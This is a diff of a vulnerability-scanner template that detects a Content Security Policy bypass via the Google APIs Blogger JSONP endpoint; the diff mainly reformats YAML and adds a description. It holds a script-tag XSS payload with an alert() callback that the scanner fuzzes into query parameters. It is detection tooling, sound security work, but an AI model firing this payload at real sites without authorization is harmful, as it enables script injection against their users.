@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,googleapis-blogger,vuln
 
+  description: The website's Content Security Policy (CSP) can be bypassed when Google APIs are used with Blogger. This weakness could allow malicious scripts to run, potentially compromising user data or website integrity. The IT or web development team should review and address this configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "googleapis.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "googleapis.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: googleapis_blogger_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: googleapis_blogger_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://www.googleapis.com/blogger/v3/blogs/1/posts/1?callback=alert()"></script>'
+  payloads:
+    injection:
+    - '<script src="https://www.googleapis.com/blogger/v3/blogs/1/posts/1?callback=alert()"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "googleapis_blogger_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "googleapis_blogger_csp_xss == true"
 # digest: 490a0046304402200d22582e4efbeb7027a57d71d752767fd700bfad21cb92b4b553ddb37045ad1b0220415a91a62084e0192d76167483375349dff6db21b65f6418563a2ffed12ffac6:922c64590222798bb761d5b6d8e72950
